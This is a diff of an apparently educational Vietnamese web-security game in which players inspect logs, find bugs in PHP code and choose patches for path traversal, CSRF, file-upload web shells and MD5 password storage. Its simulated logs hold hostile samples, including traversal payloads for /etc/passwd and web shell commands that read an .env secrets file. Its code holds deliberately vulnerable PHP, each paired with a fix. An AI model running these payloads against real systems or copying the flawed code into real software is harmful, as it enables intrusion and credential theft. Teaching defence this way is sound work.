+  replay:[['legit','GET /download.php?file=report-2026-11.pdf'],['attack','GET /download.php?file=../../../../etc/passwd'],['attack','GET /download.php?file=....//....//....//....//etc/passwd'],['attack','GET /download.php?file=../private/salary-2026.pdf'],['legit','GET /download.php?file=invoice-881.pdf']],
+  lesson:{title:'Path traversal',points:[
+    'Nguyên nhân: ghép input vào đường dẫn file mà không kiểm tra đường dẫn cuối cùng.',
+    'Chuẩn hoá bằng realpath() rồi so tiền tố với thư mục gốc được phép.',
+    'Lọc chuỗi "../" dễ bị vượt qua bằng cách viết lồng hoặc mã hoá.',
+    'Tốt hơn nữa: tra file theo id trong DB, không nhận tên file từ người dùng.']}
+},
+{
+  id:'csrf', host:'web-03', sev:'SEV-2', title:'Email tài khoản bị đổi hàng loạt',
+  brief:'Nhiều khách hàng báo email tài khoản bị đổi dù họ không thao tác gì, chỉ bấm vào một link quà tặng. Log của web-03:',
+  logAsk:'Bấm vào dòng log cho thấy request đổi email không đến từ trang của mình.',
+  logs:[
+    '16:05:11 POST /account/email.php  user=2001 referer=https://shop.example/account     email=an@shop.example        302',
+    '16:07:42 POST /account/email.php  user=3050 referer=https://free-gift.evil.example/  email=attacker@evil.example  302',
+    '16:07:43 POST /account/email.php  user=3051 referer=https://free-gift.evil.example/  email=attacker@evil.example  302',
+    '16:08:20 POST /account/password-reset.php  email=attacker@evil.example               200'],
+  logAnswer:[1,2],
+  logHint:{3:'Đây là bước tiếp theo của kẻ tấn công sau khi đã đổi được email. Hãy tìm request đã đổi email.'},
+  logOk:'Đúng. Request được gửi từ một trang bên ngoài nhưng vẫn mang phiên đăng nhập của nạn nhân, vì trình duyệt tự gửi cookie kèm theo. Đây là CSRF.',
+  codeAsk:'Bấm vào dòng thực hiện thay đổi mà chưa xác minh request đến từ form của chính trang.',
+  code:`<?php
+session_start();
+if (!isset($_SESSION['user_id'])) { http_response_code(401); exit; }
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $email = filter_input(INPUT_POST, 'email', FILTER_VALIDATE_EMAIL);
+    if ($email === false || $email === null) { http_response_code(400); exit; }
+    updateEmail($_SESSION['user_id'], $email);
+    header('Location: /account');
+}`,
+  codeAnswer:[7],
+  near:{3:'Phiên đăng nhập ở đây là hợp lệ, vì trình duyệt tự gửi cookie kèm request từ trang khác. Vậy còn thiếu kiểm tra gì trước khi ghi dữ liệu?',4:'Trang bên ngoài cũng tự submit được form POST, nên kiểm tra method không đủ.',5:'Validate định dạng email là đúng, nhưng email của kẻ tấn công cũng hợp lệ.'},
+  codeOk:'Đúng. Dữ liệu được ghi chỉ dựa vào cookie phiên. Không có gì chứng minh người dùng đã chủ động gửi form này từ trang của mình.',
+  patches:[
+    {name:'Kiểm tra header Referer có chứa tên miền',
+     code:`$ref = $_SERVER['HTTP_REFERER'] ?? '';
+if (strpos($ref, 'shop.example') === false) {
+    http_response_code(403);
+    exit;
+}`,
+     out:[['302, đổi email thành công',1],['403 Forbidden',1],['302, email bị đổi',0],['403, người dùng hợp lệ bị chặn',0]],
+     verdict:'Tên miền shop.example.evil.example cũng chứa chuỗi "shop.example". Ngoài ra, người dùng có trình duyệt không gửi Referer bị chặn oan.'},
+    {name:'CSRF token gắn với phiên, so sánh bằng hash_equals()', good:true,
+     code:`// Khi hiển thị form: tạo token một lần cho mỗi phiên
+// $_SESSION['csrf_token'] = bin2hex(random_bytes(32));
+$expected = $_SESSION['csrf_token'] ?? '';
+$token = $_POST['csrf_token'] ?? '';
+if ($expected === '' || !is_string($token)
+    || !hash_equals($expected, $token)) {
+    http_response_code(403);
+    exit;
+}`,
+     out:[['302, đổi email thành công',1],['403 Forbidden',1],['403 Forbidden',1],['302, đổi email thành công',1]],
+     verdict:'Trang bên ngoài không đọc được token nằm trong form của trang mình, nên không tạo được request hợp lệ. Cách này không phụ thuộc vào Referer.'},
+    {name:'Thêm trường ẩn confirm=yes vào form',
+     code:`if (($_POST['confirm'] ?? '') !== 'yes') {
+    http_response_code(403);
+    exit;
+}`,
+     out:[['302, đổi email thành công',1],['302, email bị đổi',0],['302, email bị đổi',0],['302, đổi email thành công',1]],
+     verdict:'Giá trị cố định thì ai xem mã nguồn form cũng chép lại được. Token phải ngẫu nhiên và gắn với từng phiên.'}],
+  replay:[['legit','Người dùng gửi form trên https://shop.example/account'],['attack','Form tự submit từ https://free-gift.evil.example/'],['attack','Form tự submit từ https://shop.example.evil.example/'],['legit','Người dùng gửi form, trình duyệt không gửi header Referer']],
+  lesson:{title:'CSRF (Cross-site request forgery)',points:[
+    'Trình duyệt tự gửi cookie kèm mọi request tới site, kể cả request do trang khác tạo ra.',
+    'Mọi request thay đổi dữ liệu cần token ngẫu nhiên gắn với phiên, so sánh bằng hash_equals().',
+    'Kiểm tra Referer dễ sai và dễ chặn nhầm người dùng thật.',
+    'Lớp bổ sung: đặt cookie phiên với SameSite=Lax hoặc Strict.']}
+},
+{
+  id:'upload', host:'cdn-01', sev:'SEV-1', title:'Có lệnh hệ thống chạy từ thư mục uploads',
+  brief:'Hệ thống giám sát phát hiện tiến trình web chạy lệnh shell. Log của cdn-01:',
+  logAsk:'Bấm vào một dòng log cho thấy dấu hiệu tấn công.',
+  logs:[
+    '20:31:05 POST /upload.php  name=avatar.png  type=image/png  size=48211   200',
+    '20:33:17 POST /upload.php  name=shell.php   type=image/png  size=74      200',
+    '20:33:25 GET  /uploads/shell.php?cmd=id                                  200  "uid=33(www-data)"',
+    '20:33:31 GET  /uploads/shell.php?cmd=cat+/var/app/.env                   200'],
+  logAnswer:[1,2,3],
+  logOk:'Đúng. Một file .php được tải lên dưới danh nghĩa ảnh PNG, sau đó được gọi qua URL để chạy lệnh trên máy chủ.',
+  codeAsk:'Bấm vào một dòng code tin vào dữ liệu do client gửi lên.',
+  code:`<?php
+$f = $_FILES['avatar'] ?? null;
+if ($f === null || $f['error'] !== UPLOAD_ERR_OK) { http_response_code(400); exit; }
+if ($f['type'] !== 'image/png') { http_response_code(415); exit; }
+$dest = __DIR__ . '/uploads/' . $f['name'];
+move_uploaded_file($f['tmp_name'], $dest);
+echo '/uploads/' . $f['name'];`,
+  codeAnswer:[4,5],
+  near:{3:'Kiểm tra mã lỗi upload là đúng. Hãy xem các trường khác của $_FILES.',6:'move_uploaded_file() chỉ ghi vào đường dẫn đã được ghép ở dòng trên.'},
+  codeOk:'Đúng. Có hai chỗ tin vào client: $f[\'type\'] là header do trình duyệt tự khai, và $f[\'name\'] được dùng nguyên làm tên file nên giữ luôn đuôi .php.',
+  patches:[
+    {name:'Kiểm tra tên file có chứa .png',
+     code:`if (strpos($f['name'], '.png') === false) {
+    http_response_code(415);
+    exit;
+}
+$dest = __DIR__ . '/uploads/' . $f['name'];`,
+     out:[['200, lưu thành công',1],['415, bị từ chối',1],['200, shell.png.php được lưu và chạy được',0],['415, bị từ chối',1],['415, ảnh hợp lệ bị từ chối',0]],
+     verdict:'"shell.png.php" có chứa ".png" nhưng đuôi thật vẫn là .php. Đồng thời file "photo.PNG" viết hoa bị từ chối oan.'},
+    {name:'Kiểm tra nội dung bằng finfo và tự đặt tên file', good:true,
+     code:`$mime = (new finfo(FILEINFO_MIME_TYPE))->file($f['tmp_name']);
+if ($mime !== 'image/png') {
+    http_response_code(415);
+    exit;
+}
+$name = bin2hex(random_bytes(16)) . '.png';
+$dest = __DIR__ . '/uploads/' . $name;
+move_uploaded_file($f['tmp_name'], $dest);
+echo '/uploads/' . $name;`,
+     out:[['200, lưu với tên ngẫu nhiên .png',1],['415, nội dung không phải PNG',1],['415, nội dung không phải PNG',1],['415, nội dung không phải PNG',1],['200, lưu với tên ngẫu nhiên .png',1]],
+     verdict:'Loại file được xác định từ nội dung thật, và tên file do server tự đặt. Kể cả một file PNG có nhúng mã PHP cũng được lưu với đuôi .png nên không chạy được.'},
+    {name:'Chặn đuôi .php',
+     code:`if (substr($f['name'], -4) === '.php') {
+    http_response_code(415);
+    exit;
+}
+$dest = __DIR__ . '/uploads/' . $f['name'];`,
+     out:[['200, lưu thành công',1],['415, bị từ chối',1],['415, bị từ chối',1],['200, shell.phtml được lưu và chạy được',0],['200, lưu thành công',1]],
+     verdict:'Máy chủ này cũng chạy file .phtml như PHP. Danh sách chặn luôn thiếu một trường hợp nào đó, nên dùng danh sách cho phép.'}],
+  replay:[['legit','Upload avatar.png (ảnh PNG thật)'],['attack','Upload shell.php, khai type=image/png'],['attack','Upload shell.png.php, khai type=image/png'],['attack','Upload shell.phtml, khai type=image/png'],['legit','Upload photo.PNG (ảnh PNG thật)']],
+  lesson:{title:'Upload file không kiểm soát',points:[
+    'Mọi trường trong $_FILES trừ tmp_name đều do client khai, không dùng để quyết định.',
+    'Xác định loại file từ nội dung (finfo) và đối chiếu với danh sách cho phép.',
+    'Server tự đặt tên và đuôi file, không dùng tên gốc.',
+    'Lớp bổ sung: tắt thực thi PHP trong thư mục uploads hoặc lưu ngoài web root.']}
+},
+{
+  id:'md5', host:'auth-01', sev:'SEV-1', title:'Nhiều tài khoản bị đăng nhập trái phép',
+  brief:'Bản sao bảng users đã lộ ra ngoài từ một sự cố trước. Giờ nhiều tài khoản bị đăng nhập từ cùng một địa chỉ. Log của auth-01:',
+  logAsk:'Bấm vào một dòng log bất thường.',
+  logs:[
+    '03:40:01 login ok  user=an@shop.example    ip=198.51.100.7',
+    '03:41:10 login ok  user=binh@shop.example  ip=203.0.113.50  attempt=1',
+    '03:41:11 login ok  user=chi@shop.example   ip=203.0.113.50  attempt=1',
+    '03:41:12 login ok  user=dung@shop.example  ip=203.0.113.50  attempt=1',
+    '03:41:30 audit: users.password sample = 5f4dcc3b5aa765d61d8327deb882cf99'],
+  logAnswer:[1,2,3,4],
+  logOk:'Đúng. Một địa chỉ IP đăng nhập đúng ngay lần đầu vào nhiều tài khoản, tức là kẻ tấn công đã biết mật khẩu. Hash mẫu dài 32 ký tự hex là MD5 không có salt (đây là MD5 của chữ "password"), tra bảng có sẵn là ra.',
+  codeAsk:'Bấm vào một dòng code khiến mật khẩu dễ bị khôi phục từ DB.',
+  code:`<?php
+function register(PDO $pdo, string $email, string $password): void {
+    $hash = md5($password);
+    $stmt = $pdo->prepare('INSERT INTO users (email, password) VALUES (:e, :p)');
+    $stmt->execute([':e' => $email, ':p' => $hash]);
+}
+function login(PDO $pdo, string $email, string $password): bool {
+    $stmt = $pdo->prepare('SELECT password FROM users WHERE email = :e');
+    $stmt->execute([':e' => $email]);
+    $hash = $stmt->fetchColumn();
+    return $hash !== false && $hash === md5($password);
+}`,
+  codeAnswer:[3,11],
+  near:{4:'Câu INSERT dùng prepared statement, không có vấn đề. Hãy xem giá trị được lưu vào cột password.',8:'Câu SELECT này an toàn. Vấn đề nằm ở thuật toán hash.'},
+  codeOk:'Đúng. MD5 tính rất nhanh và không có salt, nên hash bị lộ có thể tra ngược hoặc dò hàng loạt.',
+  patches:[
+    {name:'Đổi sang SHA-1 kèm salt cố định',
+     code:`$hash = sha1('s3cr3t-salt' . $password);
+// login:
+return $hash !== false && $hash === sha1('s3cr3t-salt' . $password);`,
+     out:[['Không đăng nhập được, hash cũ không còn khớp',0],['Đăng nhập được',1],['Dò ra hàng loạt, SHA-1 cũng tính rất nhanh',0],['Giống nhau, vì salt dùng chung',0]],
+     verdict:'SHA-1 vẫn là hàm hash nhanh, salt cố định không ngăn được dò hàng loạt. Bản vá còn khoá toàn bộ người dùng cũ vì không có bước chuyển đổi.'},
+    {name:'password_hash() và tự nâng cấp hash cũ khi đăng nhập', good:true,
+     code:`// register:
+$hash = password_hash($password, PASSWORD_DEFAULT);
+// login:
+if ($hash === false) {
+    return false;
+}
+if (strlen($hash) === 32 && hash_equals($hash, md5($password))) {
+    saveHash($pdo, $email, password_hash($password, PASSWORD_DEFAULT));
+    return true;
+}
+return password_verify($password, $hash);`,
+     out:[['Đăng nhập được, hash được nâng lên bcrypt',1],['Đăng nhập được',1],['Không khả thi ở quy mô lớn, bcrypt chậm có chủ đích',1],['Khác nhau, mỗi hash có salt ngẫu nhiên',1]],
+     verdict:'password_hash() dùng thuật toán chậm có chủ đích và salt ngẫu nhiên cho từng mật khẩu. Người dùng cũ vẫn đăng nhập được và hash MD5 được thay dần.'},
+    {name:'Giữ MD5, bắt mật khẩu mới dài từ 12 ký tự',
+     code:`if (strlen($password) < 12) {
+    throw new InvalidArgumentException('Mật khẩu quá ngắn');
+}
+$hash = md5($password);`,
+     out:[['Đăng nhập được',1],['Đăng nhập được',1],['Hash MD5 cũ vẫn bị dò ra hàng loạt',0],['Giống nhau, vì không có salt',0]],
+     verdict:'Quy định độ dài chỉ áp dụng cho mật khẩu mới. Toàn bộ hash MD5 đang nằm trong DB vẫn yếu như trước.'}],
+  replay:[['legit','Người dùng cũ (hash MD5 trong DB) đăng nhập đúng mật khẩu'],['legit','Người dùng mới đăng ký rồi đăng nhập'],['attack','Kẻ tấn công dò mật khẩu từ bản sao DB bằng GPU'],['check','Hai người dùng đặt cùng mật khẩu có hash khác nhau không?']],
+  lesson:{title:'Lưu mật khẩu',points:[
+    'MD5 và SHA-1 được thiết kế để tính nhanh, nên không phù hợp cho mật khẩu.',
+    'Dùng password_hash() và password_verify(): thuật toán chậm, salt ngẫu nhiên từng hash.',
+    'Khi đổi thuật toán phải có đường chuyển đổi cho hash cũ, ví dụ nâng cấp lúc đăng nhập.',
+    'Sau sự cố lộ DB: buộc đổi mật khẩu và huỷ các phiên đang mở.']}
+}];
+
+const KIND = {attack:'TẤN CÔNG', legit:'HỢP LỆ', bad:'DỮ LIỆU XẤU', check:'KIỂM TRA'};
+const STEPS = ['1 Điều tra','2 Tìm lỗi','3 Vá','4 Theo dõi'];
+const REDUCED = matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+/* ============================================================
+   2. TRẠNG THÁI GAME
+   ============================================================ */
+const S = {started:false, solved:[], xp:0, coin:0, stab:100};   // lưu qua claude.hot
+const prog = {};            // tiến độ từng sự cố trong phiên: {step, ok, fb, pick, patch, wrong}
+let active = -1;            // chỉ số sự cố đang báo động
+let openInc = -1;           // sự cố đang mở trong cửa sổ
+const $ = id => document.getElementById(id);
+const esc = s => s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+const hl = s => esc(s).replace(/('[^'\n]*'|"[^"\n]*")|(\$[A-Za-z_]\w*)|\b(foreach|endforeach|as|if|exit|continue|echo|null|false|true|try|catch|die)\b/g,
+  (m,a,b,c) => a ? '<i class="s">'+a+'</i>' : b ? '<i class="v">'+b+'</i>' : '<i class="k">'+c+'</i>');
+
+function hud(){
+  const lv = Math.floor(S.xp/150)+1;
+  $('lv').textContent = lv;
+  $('xp').textContent = S.xp+' XP';
+  $('xpbar').style.width = (S.xp%150)/150*100+'%';
+  $('coin').textContent = S.coin;
+  $('stabv').textContent = S.stab+'%';
+  $('stab').classList.toggle('low', S.stab < 70);
+  $('tk').textContent = S.solved.length+'/'+INCIDENTS.length;
+  if (typeof drawScreen === 'function') drawScreen();
+}
+let toastT;
+function toast(title, sub, good){
+  const t = $('toast');
+  t.firstElementChild.textContent = title; t.lastElementChild.textContent = sub;
+  t.classList.toggle('good', !!good); t.classList.add('on');
+  clearTimeout(toastT); toastT = setTimeout(() => t.classList.remove('on'), 4500);
+}
+function penalty(n){ S.stab = Math.max(0, S.stab-n); hud(); }
+
+/* ============================================================
+   3. CẢNH 3D
+   ============================================================ */
+const T = THREE;
+const canvas = $('scene');
+const renderer = new T.WebGLRenderer({canvas, antialias:true});
+renderer.setPixelRatio(Math.min(devicePixelRatio, 2));
+renderer.shadowMap.enabled = true;
+renderer.shadowMap.type = T.PCFSoftShadowMap;
+const scene = new T.Scene();
+scene.background = new T.Color(0x0b1420);
+scene.fog = new T.Fog(0x0b1420, 24, 50);
+const camera = new T.PerspectiveCamera(45, 1, 0.1, 100);
+
+scene.add(new T.HemisphereLight(0x9fc4e8, 0x0a1018, 0.75));
+const sun = new T.DirectionalLight(0xdfeaff, 0.7);
+sun.position.set(6, 14, 8); sun.castShadow = true;
+sun.shadow.mapSize.set(1024, 1024);
+Object.assign(sun.shadow.camera, {left:-16, right:16, top:12, bottom:-12, near:1, far:40});
+scene.add(sun);
+const glowA = new T.PointLight(0x5cd6e0, 0.9, 16); glowA.position.set(-8, 3.5, -2); scene.add(glowA);
+const glowB = new T.PointLight(0xf2a541, 0.6, 14); glowB.position.set(8, 3.5, 4); scene.add(glowB);
+
+const std = (color, o) => new T.MeshStandardMaterial(Object.assign({color, roughness:.65, metalness:.25}, o));
+function box(w, h, d, mat, x, y, z, parent){
+  const m = new T.Mesh(new T.BoxGeometry(w, h, d), mat);
+  m.position.set(x, y, z); m.castShadow = true; m.receiveShadow = true;
+  (parent || scene).add(m); return m;
+}
+
+// Sàn, tường, dải đèn
+const floor = new T.Mesh(new T.PlaneGeometry(28, 18), std(0x15212e, {roughness:.5, metalness:.35}));
+floor.rotation.x = -Math.PI/2; floor.receiveShadow = true; scene.add(floor);
+const grid = new T.GridHelper(28, 28, 0x2a4257, 0x1b2c3c); grid.position.y = .01; grid.scale.z = 18/28; scene.add(grid);
+const wallMat = std(0x121c28, {roughness:.9});
+box(28, 6, .4, wallMat, 0, 3, -9.2);
+box(.4, 6, 18, wallMat, -14.2, 3, 0);
+box(.4, 6, 18, wallMat, 14.2, 3, 0);
+box(28, .08, .1, new T.MeshBasicMaterial({color:0x5cd6e0}), 0, .3, -8.95);
+box(28, .08, .1, new T.MeshBasicMaterial({color:0x5cd6e0}), 0, 5.2, -8.95);
+
+function labelSprite(text, color){
+  const c = document.createElement('canvas'); c.width = 256; c.height = 64;
+  const g = c.getContext('2d');
+  g.fillStyle = '#0e1926'; g.fillRect(0, 0, 256, 64);
+  g.strokeStyle = color; g.lineWidth = 4; g.strokeRect(2, 2, 252, 60);
+  g.fillStyle = color; g.font = '600 34px ui-monospace,Menlo,Consolas,monospace';
+  g.textAlign = 'center'; g.textBaseline = 'middle'; g.fillText(text, 128, 34);
+  const s = new T.Sprite(new T.SpriteMaterial({map:new T.CanvasTexture(c)}));
+  s.scale.set(1.8, .45, 1); return s;
+}
+
+const obstacles = [];   // AABB trên mặt sàn
+const stations = [];    // máy có thể phát sinh sự cố
+const allLeds = [];
+const ledGeo = new T.BoxGeometry(.12, .05, .03);
+const rackMat = std(0x1a2633, {metalness:.6, roughness:.4});
+const rackFace = std(0x0d1620, {metalness:.3});
+
+function makeRack(x, z, name){
+  const g = new T.Group(); g.position.set(x, 0, z); scene.add(g);
+  box(1.6, 3, 1.2, rackMat, 0, 1.5, 0, g);
+  box(1.4, 2.8, .04, rackFace, 0, 1.5, .61, g);
+  const leds = [];
+  for (let r = 0; r < 8; r++) {
+    box(1.3, .02, .02, std(0x2a3d50), 0, .42+r*.31, .64, g).castShadow = false;
+    for (let c = 0; c < 3; c++) {
+      const m = new T.Mesh(ledGeo, new T.MeshBasicMaterial({color:0x56d68b}));
+      m.position.set(-.5+c*.2, .3+r*.31, .64); g.add(m);
+      leds.push(m.material);
+    }
+  }
+  const lab = labelSprite(name, '#8ea3b5'); lab.position.set(0, 3.35, 0); g.add(lab);
+  obstacles.push({x0:x-.8, x1:x+.8, z0:z-.6, z1:z+.6});
+  const st = {name, group:g, leds, state:'idle', front:new T.Vector3(x, 0, z+1.5), top:3.9, label:lab};
+  allLeds.push(st);
+  return st;
+}
+const rowA = -4.6, rowB = 1.4;
+const names = {'-6.5,-4.6':'web-01', '6.5,-4.6':'api-01', '6.5,1.4':'web-02',
+  '-4,1.4':'file-01', '-4,-4.6':'web-03', '9,-4.6':'cdn-01', '-9,1.4':'auth-01'};
+let n = 3;
+for (const z of [rowA, rowB]) for (const x of [-9, -6.5, -4, 4, 6.5, 9]) {
+  const key = x+','+z;
+  const st = makeRack(x, z, names[key] || 'db-0'+(n++ % 9));
+  if (names[key]) stations.push(st);
+}
+
+// Bàn trực với màn hình (batch-01)
+(function(){
+  const g = new T.Group(); g.position.set(0, 0, -6.4); scene.add(g);
+  box(3.4, .1, 1.2, std(0x24384b), 0, .95, 0, g);
+  for (const x of [-1.5, 1.5]) box(.1, .95, 1, std(0x1a2633), x, .47, 0, g);
+  const leds = [];
+  for (const x of [-.9, .2]) {
+    box(1, .65, .06, std(0x0d1620), x, 1.5, -.2, g);
+    const scr = new T.Mesh(new T.PlaneGeometry(.9, .55), new T.MeshBasicMaterial({color:0x56d68b}));
+    scr.position.set(x, 1.5, -.16); g.add(scr); leds.push(scr.material);
+    box(.08, .25, .08, std(0x1a2633), x, 1.1, -.2, g);
+  }
+  box(.5, .6, .5, std(0x1a2633, {metalness:.6}), 1.25, 1.3, 0, g);
+  const lab = labelSprite('batch-01', '#8ea3b5'); lab.position.set(0, 2.25, 0); g.add(lab);
+  obstacles.push({x0:-1.7, x1:1.7, z0:-7, z1:-5.8});
+  const st = {name:'batch-01', group:g, leds, state:'idle', front:new T.Vector3(0, 0, -4.9), top:2.8, label:lab, desk:true};
+  stations.push(st); allLeds.push(st);
+})();
+const stationOf = inc => stations.find(s => s.name === inc.host);
+
+// Màn hình trạng thái trên tường
+const scrCanvas = document.createElement('canvas'); scrCanvas.width = 1024; scrCanvas.height = 300;
+const scrTex = new T.CanvasTexture(scrCanvas);
+const wallScreen = new T.Mesh(new T.PlaneGeometry(8.2, 2.4), new T.MeshBasicMaterial({map:scrTex}));
+wallScreen.position.set(0, 3.9, -8.95); scene.add(wallScreen);
+box(8.5, 2.7, .1, std(0x0a1119), 0, 3.9, -9.02);
+function drawScreen(){
+  const g = scrCanvas.getContext('2d');
+  g.fillStyle = '#0a141f'; g.fillRect(0, 0, 1024, 300);
+  g.font = '600 34px ui-monospace,Menlo,Consolas,monospace'; g.textBaseline = 'middle';
+  g.fillStyle = '#8ea3b5'; g.textAlign = 'left'; g.fillText('TRẠNG THÁI HỆ THỐNG', 36, 44);
+  g.textAlign = 'right'; g.fillStyle = S.stab < 70 ? '#ff5d5d' : '#56d68b'; g.fillText('ỔN ĐỊNH '+S.stab+'%', 988, 44);
+  g.strokeStyle = '#2a4257'; g.lineWidth = 2; g.beginPath(); g.moveTo(36, 78); g.lineTo(988, 78); g.stroke();
+  INCIDENTS.forEach((inc, i) => {
+    const x = 36+(i%4)*244, y = 122+Math.floor(i/4)*96;
+    const st = S.solved.includes(inc.id) ? ['ĐÃ VÁ', '#56d68b'] : i === active ? ['BÁO ĐỘNG', '#ff5d5d'] : ['OK', '#5cd6e0'];
+    g.fillStyle = st[1]; g.beginPath(); g.arc(x+12, y, 11, 0, 7); g.fill();
+    g.textAlign = 'left'; g.fillStyle = '#e6eef5'; g.font = '600 32px ui-monospace,Menlo,Consolas,monospace'; g.fillText(inc.host, x+34, y+2);
+    g.fillStyle = st[1]; g.font = '600 24px ui-monospace,Menlo,Consolas,monospace'; g.fillText(st[0], x+34, y+38);
+  });
+  scrTex.needsUpdate = true;
+}
+
+// Dấu báo động trên máy
+const markerGeo = new T.OctahedronGeometry(.32);
+function setState(st, state){
+  st.state = state;
+  if (st.marker) { st.group.remove(st.marker); st.marker = null; }
+  if (state === 'alert') {
+    const m = new T.Group(); m.position.y = st.top;
+    m.add(new T.Mesh(markerGeo, new T.MeshBasicMaterial({color:0xff5d5d})));
+    const ring = new T.Mesh(new T.RingGeometry(.9, 1.05, 40), new T.MeshBasicMaterial({color:0xff5d5d, transparent:true, opacity:.8, side:T.DoubleSide}));
+    ring.rotation.x = -Math.PI/2; ring.position.set(0, -st.top+.03, st.front.z-st.group.position.z); m.add(ring);
+    const l = new T.PointLight(0xff4040, 2.2, 9); l.position.set(0, -1, 1); m.add(l);
+    m.userData = {ring, light:l};
+    st.group.add(m); st.marker = m;
+  }
+  const c = state === 'alert' ? 0xff5d5d : 0x56d68b;
+  st.leds.forEach(l => l.color.setHex(c));
+}
+
+// Nhân vật
+const player = new T.Group(); scene.add(player);
+const P = {legs:[], arms:[]};
+(function(){
+  const hoodie = std(0xf2a541, {roughness:.8, metalness:0}), pants = std(0x24384b, {metalness:0}), skin = std(0xe9b68c, {metalness:0}), dark = std(0x1c1410, {metalness:0});
+  for (const s of [-1, 1]) {
+    const hip = new T.Group(); hip.position.set(.17*s, .78, 0); player.add(hip);
+    box(.24, .78, .26, pants, 0, -.39, 0, hip); box(.26, .12, .36, dark, 0, -.74, .05, hip); P.legs.push(hip);
+    const sh = new T.Group(); sh.position.set(.46*s, 1.5, 0); player.add(sh);
+    box(.2, .66, .22, hoodie, 0, -.3, 0, sh); box(.16, .14, .16, skin, 0, -.68, 0, sh); P.arms.push(sh);
+  }
+  box(.72, .8, .42, hoodie, 0, 1.18, 0, player);
+  box(.5, .5, .2, std(0x2a4257, {metalness:0}), 0, 1.2, -.3, player);           // ba lô
+  const head = new T.Mesh(new T.SphereGeometry(.29, 20, 16), skin); head.position.y = 1.86; head.castShadow = true; player.add(head);
+  const hair = new T.Mesh(new T.SphereGeometry(.31, 20, 12, 0, Math.PI*2, 0, Math.PI*.55), dark); hair.position.y = 1.9; hair.rotation.x = -.25; player.add(hair);
+  box(.44, .1, .04, std(0x0d1620), 0, 1.88, .27, player);                        // kính
+  const band = new T.Mesh(new T.TorusGeometry(.32, .035, 8, 24, Math.PI), dark); band.position.y = 1.9; player.add(band);   // tai nghe
+  for (const s of [-1, 1]) box(.08, .18, .16, std(0x5cd6e0, {emissive:0x1b5e66}), .33*s, 1.86, 0, player);
+})();
+player.position.set(0, 0, 5);
+
+// Bot đồng hành
+const bot = new T.Group(); scene.add(bot);
+bot.add(new T.Mesh(new T.SphereGeometry(.2, 20, 16), std(0xdfeaf2, {metalness:.5, roughness:.3})));
+const eye = new T.Mesh(new T.CircleGeometry(.09, 20), new T.MeshBasicMaterial({color:0x5cd6e0})); eye.position.z = .19; bot.add(eye);
+const botLight = new T.PointLight(0x5cd6e0, .6, 4); bot.add(botLight);
+bot.position.set(-1, 2.2, 5);
+
+// Hạt ăn mừng
+const bursts = [];
+function burst(pos, color){
+  if (REDUCED) return;
+  const N = 70, geo = new T.BufferGeometry(), arr = new Float32Array(N*3), vel = [];
+  for (let i = 0; i < N; i++) {
+    arr[i*3] = pos.x; arr[i*3+1] = pos.y; arr[i*3+2] = pos.z;
+    vel.push((Math.random()-.5)*5, Math.random()*5+2, (Math.random()-.5)*5);
+  }
+  geo.setAttribute('position', new T.BufferAttribute(arr, 3));
+  const pts = new T.Points(geo, new T.PointsMaterial({color, size:.14, transparent:true}));
+  scene.add(pts); bursts.push({pts, vel, life:1.6});
+}
+
+/* ============================================================
+   4. ĐIỀU KHIỂN
+   ============================================================ */
+const keys = {};
+let target = null, pending = null;      // điểm bấm trên sàn; máy sẽ mở khi tới nơi
+const modalOpen = () => $('modal').classList.contains('on');
+const busy = () => modalOpen() || $('intro').classList.contains('on') || $('outro').classList.contains('on');
+addEventListener('keydown', e => {
+  if (e.key === 'Escape' && modalOpen()) { closeModal(); return; }
+  if (busy()) return;
+  const k = e.key.toLowerCase();
+  keys[k] = true;
+  if ((k === 'e' || k === 'enter') && near) { e.preventDefault(); openModal(near); }
+  if (['arrowup','arrowdown','arrowleft','arrowright',' '].includes(k)) e.preventDefault();
+});
+addEventListener('keyup', e => { keys[e.key.toLowerCase()] = false; });
+addEventListener('blur', () => { for (const k in keys) keys[k] = false; });
+
+const ray = new T.Raycaster(), ptr = new T.Vector2(), ground = new T.Plane(new T.Vector3(0, 1, 0), 0);
+canvas.addEventListener('pointerdown', e => {
+  if (busy()) return;
+  const r = canvas.getBoundingClientRect();
+  ptr.set((e.clientX-r.left)/r.width*2-1, -(e.clientY-r.top)/r.height*2+1);
+  ray.setFromCamera(ptr, camera);
+  pending = null;
+  for (const st of stations) if (st.state === 'alert' && ray.intersectObject(st.group, true).length) { target = st.front.clone(); pending = st; return; }
+  const hit = new T.Vector3();
+  if (ray.ray.intersectPlane(ground, hit)) target = hit;
+});
+$('promptBtn').onclick = () => near && openModal(near);
+
+function blocked(x, z){
+  if (Math.abs(x) > 13.5 || z < -8.5 || z > 8.4) return true;
+  const r = .42;
+  for (const o of obstacles) if (x > o.x0-r && x < o.x1+r && z > o.z0-r && z < o.z1+r) return true;
+  return false;
+}
+
+/* ============================================================
+   5. VÒNG LẶP
+   ============================================================ */
+let near = null, walkT = 0, last = performance.now(), time = 0;
+const camOff = new T.Vector3();
+function resize(){
+  const w = innerWidth, h = innerHeight;
+  renderer.setSize(w, h, false); camera.aspect = w/h; camera.updateProjectionMatrix();
+  const k = camera.aspect < 1 ? 1.55 : 1;
+  camOff.set(0, 13.5*k, 11*k);
+}
+addEventListener('resize', resize); resize();
+camera.position.copy(player.position).add(camOff);
+
+function tick(now){
+  const dt = Math.min(.05, (now-last)/1000); last = now; time += dt;
+  let dx = 0, dz = 0;
+  if (!busy()) {
+    dx = (keys.d||keys.arrowright ? 1 : 0)-(keys.a||keys.arrowleft ? 1 : 0);
+    dz = (keys.s||keys.arrowdown ? 1 : 0)-(keys.w||keys.arrowup ? 1 : 0);
+    if (dx || dz) { target = null; pending = null; }
+    else if (target) {
+      dx = target.x-player.position.x; dz = target.z-player.position.z;
+      if (Math.hypot(dx, dz) < .15) { dx = dz = 0; target = null; if (pending && pending.state === 'alert') openModal(pending); pending = null; }
+    }
+  }
+  const len = Math.hypot(dx, dz);
+  if (len > 0) {
+    dx /= len; dz /= len;
+    const step = 5.5*dt, p = player.position;
+    let moved = false;
+    if (!blocked(p.x+dx*step, p.z)) { p.x += dx*step; moved = true; }
+    if (!blocked(p.x, p.z+dz*step)) { p.z += dz*step; moved = true; }
+    if (!moved && target) { target = null; if (pending && p.distanceTo(pending.front) < 2.2) openModal(pending); pending = null; }
+    let d = Math.atan2(dx, dz)-player.rotation.y;
+    d = Math.atan2(Math.sin(d), Math.cos(d));
